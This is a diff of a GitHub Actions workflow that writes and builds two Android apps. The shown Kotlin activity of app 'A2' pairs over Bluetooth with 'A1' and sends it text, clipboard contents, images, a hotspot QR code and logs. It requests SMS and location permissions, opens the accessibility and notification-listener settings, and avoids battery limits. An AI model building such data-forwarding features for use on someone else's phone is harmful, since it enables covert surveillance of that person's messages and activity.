+            override fun onCreate(b: Bundle?) {
+              super.onCreate(b)
+              try {
+                setContentView(R.layout.activity_main)
+                stateText = findViewById(R.id.stateText)
+                peerText = findViewById(R.id.peerText)
+                spin = findViewById(R.id.spin)
+                deviceBox = findViewById(R.id.deviceBox)
+                input = findViewById(R.id.input)
+                logSize = findViewById(R.id.logSize)
+
+                Link.onState = { s, m -> runOnUiThread { render(s, m) } }
+                Link.onFound = { l -> runOnUiThread { fill(l) } }
+                Link.onSent = { m -> runOnUiThread { toast(m) } }
+
+                findViewById<Button>(R.id.btnScan).setOnClickListener { Link.scan() }
+                findViewById<Button>(R.id.btnStop).setOnClickListener {
+                  Link.forget(); Link.stop(); Link.boot(this)
+                  deviceBox?.removeAllViews()
+                  render("idle", "تم نسيان الجهاز — اضغط بحث للاقتران من جديد")
+                }
+                findViewById<Button>(R.id.btnSendText).setOnClickListener {
+                  if (!Link.connected()) { toast("لا يوجد اتصال"); return@setOnClickListener }
+                  Link.sendText(input?.text?.toString() ?: "")
+                  input?.setText("")
+                }
+                findViewById<Button>(R.id.btnSendImg).setOnClickListener { pickMany() }
+                findViewById<Button>(R.id.btnSendClip).setOnClickListener {
+                  if (!Link.connected()) { toast("لا يوجد اتصال"); return@setOnClickListener }
+                  val cm = getSystemService(CLIPBOARD_SERVICE) as ClipboardManager
+                  val t = cm.primaryClip?.takeIf { it.itemCount > 0 }?.getItemAt(0)?.coerceToText(this)?.toString()
+                  if (t.isNullOrBlank()) toast("الحافظة فارغة") else Link.sendText(t)
+                }
+                findViewById<Button>(R.id.btnSendLog).setOnClickListener {
+                  if (!Link.connected()) { toast("لا يوجد اتصال"); return@setOnClickListener }
+                  Link.pushLog(true)
+                }
+                findViewById<Button>(R.id.btnQr).setOnClickListener { openQr() }
+                findViewById<Button>(R.id.btnLog).setOnClickListener { showLog() }
+                findViewById<Button>(R.id.btnAcc).setOnClickListener { startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)) }
+                findViewById<Button>(R.id.btnNotif).setOnClickListener { startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS)) }
+                findViewById<Button>(R.id.btnBattery).setOnClickListener { askBattery() }
+
+                val need = mutableListOf<String>()
+                if (Build.VERSION.SDK_INT >= 31) { need += Manifest.permission.BLUETOOTH_SCAN; need += Manifest.permission.BLUETOOTH_CONNECT }
+                need += Manifest.permission.ACCESS_FINE_LOCATION
+                need += Manifest.permission.READ_SMS
+                need += Manifest.permission.RECEIVE_SMS
+                if (Build.VERSION.SDK_INT >= 33) need += Manifest.permission.POST_NOTIFICATIONS
+                val miss = need.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
+                if (miss.isNotEmpty()) requestPermissions(miss.toTypedArray(), 7) else CoreService.start(this)
+
+                render("idle", if (Link.peer() == null) "لم يتم الاقتران بعد" else "الاتصال التلقائي جارٍ...")
+                logSize?.text = "حجم السجل: ${LogStore.size(this)} بايت"
+                toast("A2 يعمل")
+              } catch (t: Throwable) {
+                val tv = TextView(this)
+                tv.text = "خطأ في التشغيل:\n$t"
+                tv.setTextColor(0xFFFFFFFF.toInt())
+                tv.setPadding(40, 120, 40, 40)
+                setContentView(tv)
+              }
+            }
+
+            override fun onRequestPermissionsResult(r: Int, p: Array<out String>, g: IntArray) {
+              super.onRequestPermissionsResult(r, p, g)
+              CoreService.start(this)
+              askBattery()
+            }
+
+            override fun onActivityResult(r: Int, c: Int, d: Intent?) {
+              super.onActivityResult(r, c, d)
+              if (r != 9 || c != RESULT_OK) return
+              val uris = mutableListOf<Uri>()
+              val cd = d?.clipData
+              if (cd != null) for (i in 0 until cd.itemCount) cd.getItemAt(i)?.uri?.let { uris.add(it) }
+              else d?.data?.let { uris.add(it) }
+              if (uris.isNotEmpty()) sendAll(uris)
+            }
+
+            private fun pickMany() {
+              if (!Link.connected()) { toast("لا يوجد اتصال"); return }
+              try {
+                val i = Intent(Intent.ACTION_GET_CONTENT).setType("image/*").putExtra(Intent.EXTRA_ALLOW_MULTIPLE, true)
+                startActivityForResult(Intent.createChooser(i, "اختر صورًا"), 9)
+              } catch (_: Throwable) { toast("لا يوجد تطبيق صور") }
+            }
+
+            private fun sendAll(uris: List<Uri>) {
+              Thread {
+                for (u in uris) {
+                  try {
+                    val bytes = contentResolver.openInputStream(u)?.use { it.readBytes() } ?: continue
+                    if (bytes.size > 8000000) { runOnUiThread { toast("صورة كبيرة تُخطّى") }; continue }
+                    Link.sendImage(bytes, "img.jpg")
+                    Thread.sleep(400)
+                  } catch (_: Throwable) {}
+                }
+              }.start()
+            }
+
+            private fun openQr() {
+              if (Build.VERSION.SDK_INT < 26) { toast("يتطلب أندرويد 8 أو أحدث"); return }
+              toast("جارٍ تشغيل الشبكة...")
+              Hotspot.start(this, object : Hotspot.Cb {
+                override fun onReady(ssid: String, pass: String) { runOnUiThread { showQr(ssid, pass) } }
+                override fun onError(m: String) { runOnUiThread { toast(m) } }
+              })
+            }
+
+            private fun showQr(ssid: String, pass: String) {
+              val bmp = Qr.make("WIFI:T:WPA;S:$ssid;P:$pass;;", 720)
+              if (bmp == null) { toast("تعذر توليد الرمز"); return }
+              val box = LinearLayout(this)
+              box.orientation = LinearLayout.VERTICAL
+              box.setPadding(dp(16), dp(16), dp(16), dp(10))
+              val iv = ImageView(this)
+              iv.setImageBitmap(bmp)
+              iv.adjustViewBounds = true
+              iv.layoutParams = LinearLayout.LayoutParams(LinearLayout.LayoutParams.MATCH_PARENT, dp(300))
+              box.addView(iv)
+              val tv = TextView(this)
+              tv.text = "الشبكة: $ssid\nكلمة المرور: $pass"
+              tv.setTextColor(getColor(R.color.text))
+              tv.textSize = 12f
+              tv.setPadding(0, dp(10), 0, dp(6))
+              box.addView(tv)
+              val row = LinearLayout(this)
+              row.orientation = LinearLayout.HORIZONTAL
+              val send = Button(this)
+              send.text = "إرسال إلى A1"
+              send.setTextColor(-1)
+              send.isAllCaps = false
+              send.setBackgroundResource(R.drawable.btn)
+              val off = Button(this)
+              off.text = "إيقاف"
+              off.setTextColor(getColor(R.color.text))
+              off.isAllCaps = false
+              off.setBackgroundResource(R.drawable.ghost)
+              row.addView(send, LinearLayout.LayoutParams(0, dp(44), 1f))
+              val lp = LinearLayout.LayoutParams(0, dp(44), 1f)
+              lp.marginStart = dp(8)
+              row.addView(off, lp)
+              box.addView(row)
+              val sv = ScrollView(this)
+              sv.addView(box)
+              val dlg = AlertDialog.Builder(this).setView(sv).create()
+              send.setOnClickListener {
+                if (!Link.connected()) { toast("لا يوجد اتصال"); return@setOnClickListener }
+                val o = ByteArrayOutputStream()
+                bmp.compress(Bitmap.CompressFormat.PNG, 100, o)
+                Link.sendImage(o.toByteArray(), "qr.png")
+                dlg.dismiss()
+              }
+              off.setOnClickListener { Hotspot.stop(); dlg.dismiss() }
+              dlg.show()
+            }
+
+            private fun render(s: String, m: String) {
+              stateText?.text = m
+              spin?.visibility = if (s == "scanning" || s == "connecting") View.VISIBLE else View.GONE
+              deviceBox?.visibility = if (s == "scanning") View.VISIBLE else View.GONE
+              peerText?.text = "الجهاز المقترن: " + (Link.peer() ?: "لا يوجد")
+            }
+
+            private fun fill(list: List<BluetoothDevice>) {
+              val box = deviceBox ?: return
+              box.removeAllViews()
+              for (d in list) {
+                val row = LinearLayout(this)
+                row.orientation = LinearLayout.HORIZONTAL
+                row.gravity = Gravity.CENTER_VERTICAL
+                row.setBackgroundResource(R.drawable.row)
+                row.setPadding(dp(10), dp(6), dp(10), dp(6))
+                val lp = LinearLayout.LayoutParams(LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT)
+                lp.bottomMargin = dp(6)
+                row.layoutParams = lp
+                val tv = TextView(this)
+                tv.text = Link.name(d) + "\n" + d.address
+                tv.setTextColor(getColor(R.color.text))
+                tv.textSize = 12f
+                tv.layoutParams = LinearLayout.LayoutParams(0, LinearLayout.LayoutParams.WRAP_CONTENT, 1f)
+                val bt = Button(this)
+                bt.text = "ربط"
+                bt.setTextColor(-1)
+                bt.textSize = 11f
+                bt.isAllCaps = false
+                bt.setBackgroundResource(R.drawable.btn)
+                bt.minWidth = 0
+                bt.minHeight = 0
+                bt.layoutParams = LinearLayout.LayoutParams(dp(64), dp(34))
+                bt.setOnClickListener { Link.pair(d) }
+                row.addView(tv)
+                row.addView(bt)
+                box.addView(row)
+              }
+            }
+
+            private fun showLog() {
+              val tv = TextView(this)
+              tv.text = ConnLog.read(this).ifBlank { "لا توجد أحداث بعد" }
+              tv.setTextColor(getColor(R.color.text))
+              tv.textSize = 11f
+              tv.setPadding(dp(14), dp(14), dp(14), dp(14))
+              val sv = ScrollView(this)
+              sv.addView(tv)
+              AlertDialog.Builder(this).setTitle("سجل الاتصالات").setView(sv)
+                .setPositiveButton("إغلاق", null)
+                .setNeutralButton("مسح") { _, _ -> ConnLog.clear(this) }
+                .show()
+            }
+
+            private fun askBattery() {
+              try {
+                val pm = getSystemService(POWER_SERVICE) as PowerManager
+                if (!pm.isIgnoringBatteryOptimizations(packageName)) {
+                  startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS).setData(Uri.parse("package:$packageName")))
+                }
+              } catch (_: Throwable) {}
+            }
+
+            private fun toast(m: String) { Toast.makeText(this, m, Toast.LENGTH_SHORT).show() }
+            private fun dp(v: Int) = (v * resources.displayMetrics.density).toInt()
+          }
+          EOF
+          ( cd a2 && gradle assembleRelease --no-daemon --stacktrace )
+
+      - name: collect
+        if: always()
+        run: |
+          mkdir -p out
+          cp a1/app/build/outputs/apk/release/app-release.apk out/A1.apk 2>/dev/null || true
+          cp a2/app/build/outputs/apk/release/app-release.apk out/A2.apk 2>/dev/null || true
+          ls -la out || true
+
+      - name: upload
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: apks
+          path: out/*.apk
+          if-no-files-found: warn
+
+      - name: check
+        run: |
+          test -f out/A1.apk
+          test -f out/A2.apk
+          echo "كلاهما جاهز"
